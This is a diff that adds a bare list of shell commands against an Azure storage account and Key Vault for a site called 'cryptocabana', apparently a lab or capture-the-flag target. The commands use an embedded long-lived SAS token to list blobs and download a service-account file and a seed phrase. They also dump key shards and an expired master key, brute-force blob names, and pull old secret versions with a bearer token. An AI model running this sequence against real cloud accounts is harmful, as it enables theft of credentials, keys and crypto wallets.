@@ -1,0 +1,66 @@
+curl -s https://cryptocabanaf5scjagc.z13.web.core.windows.net/ | tee index.html
+
+curl -s https://cryptocabanaf5scjagc.z13.web.core.windows.net/app.js 
+
+ curl -s "https://cryptocabanaf5scjagc.blob.core.windows.net/?comp=list&sv=2022-11-02&ss=b&srt=sco&sp=rl&se=2099-12-31T23:59:59Z&st=2024-01-01T00:00:00Z&spr=https&sig=ZAo05W8KXdSLM9afYCNGogNRV2N5a6aB4dQI3LXz%2Fh0%3D" | xmllint --format -
+<?xml version="1.0" encoding="utf-8"?>
+
+curl -s "https://cryptocabanaf5scjagc.blob.core.windows.net/vault/backup-service-account.json?sv=2022-11-02&ss=b&srt=sco&sp=rl&se=2099-12-31T23:59:59Z&st=2024-01-01T00:00:00Z&spr=https&sig=ZAo05W8KXdSLM9afYCNGogNRV2N5a6aB4dQI3LXz%2Fh0%3D" -o backup-service-account.json
+
+curl -s "https://cryptocabanaf5scjagc.blob.core.windows.net/vault/seed_phrase.txt?sv=2022-11-02&ss=b&srt=sco&sp=rl&se=2099-12-31T23:59:59Z&st=2024-01-01T00:00:00Z&spr=https&sig=ZAo05W8KXdSLM9afYCNGogNRV2N5a6aB4dQI3LXz%2Fh0%3D" -o seed_phrase.txt
+ cat backup-service-account.json
+
+cat seed_phrase.txt            
+
+
+az keyvault secret list --vault-name ccabana-kv-f5scjagc --output table
+
+# 2. Get detailed list with all properties
+az keyvault secret list --vault-name ccabana-kv-f5scjagc --query "[*].[name,properties.enabled,properties.expires]" -o table
+
+
+az keyvault secret show --vault-name ccabana-kv-f5scjagc --name key-shard-1 --query value -o tsv > shard1.txt
+az keyvault secret show --vault-name ccabana-kv-f5scjagc --name key-shard-2 --query value -o tsv > shard2.txt
+az keyvault secret show --vault-name ccabana-kv-f5scjagc --name key-shard-3 --query value -o tsv > shard3.txt
+
+# Also grab the expired master-key (for reference/comparison)
+az keyvault secret show --vault-name ccabana-kv-f5scjagc --name master-key --query value -o tsv > master-key.txt
+
+
+# Get the real app.js from storage
+curl -s "https://cryptocabanaf5scjagc.blob.core.windows.net/\$web/app.js?sv=2022-11-02&ss=b&srt=sco&sp=rl&se=2099-12-31T23:59:59Z&st=2024-01-01T00:00:00Z&spr=https&sig=ZAo05W8KXdSLM9afYCNGogNRV2N5a6aB4dQI3LXz%2Fh0%3D" > app-deployed.js
+                                                                                      
+cat app-deployed.js
+
+ # Try downloading them as blob files (not secrets)
+# With common naming patterns
+
+# Direct names
+curl "https://cryptocabanaf5scjagc.blob.core.windows.net/vault/key-shard-1?sv=2022-11-02&ss=b&srt=sco&sp=rl&se=2099-12-31T23:59:59Z&st=2024-01-01T00:00:00Z&spr=https&sig=ZAo05W8KXdSLM9afYCNGogNRV2N5a6aB4dQI3LXz%2Fh0%3D"
+
+curl "https://cryptocabanaf5scjagc.blob.core.windows.net/vault/key-shard-2?sv=2022-11-02&ss=b&srt=sco&sp=rl&se=2099-12-31T23:59:59Z&st=2024-01-01T00:00:00Z&spr=https&sig=ZAo05W8KXdSLM9afYCNGogNRV2N5a6aB4dQI3LXz%2Fh0%3D"
+
+curl "https://cryptocabanaf5scjagc.blob.core.windows.net/vault/key-shard-3?sv=2022-11-02&ss=b&srt=sco&sp=rl&se=2099-12-31T23:59:59Z&st=2024-01-01T00:00:00Z&spr=https&sig=ZAo05W8KXdSLM9afYCNGogNRV2N5a6aB4dQI3LXz%2Fh0%3D"
+
+# With extensions
+for ext in .txt .json .bin .backup ""; do
+  for i in 1 2 3; do
+    echo "Trying key-shard-$i$ext..."
+    curl -s "https://cryptocabanaf5scjagc.blob.core.windows.net/vault/key-shard-$i$ext?sv=2022-11-02&ss=b&srt=sco&sp=rl&se=2099-12-31T23:59:59Z&st=2024-01-01T00:00:00Z&spr=https&sig=ZAo05W8KXdSLM9afYCNGogNRV2N5a6aB4dQI3LXz%2Fh0%3D" | head -1
+  done
+done
+          
+          
+echo "Token: $TOKEN"
+
+# Step 2: Try to GET each shard directly
+for shard in key-shard-1 key-shard-2 key-shard-3 master-key; do
+  echo "=== $shard ==="
+  curl -s -H "Authorization: Bearer $TOKEN" \
+    "https://ccabana-kv-f5scjagc.vault.azure.net/secrets/$shard?api-version=7.4" | jq .
+done
+      
+OLD_VERSION=3d6492d2c6f74123bc754a9ded22b2a0
+
+curl -s -H "Authorization: Bearer $TOKEN" \
+  "https://ccabana-kv-f5scjagc.vault.azure.net/secrets/key-shard-2/$OLD_VERSION?api-version=7.4" | jq .
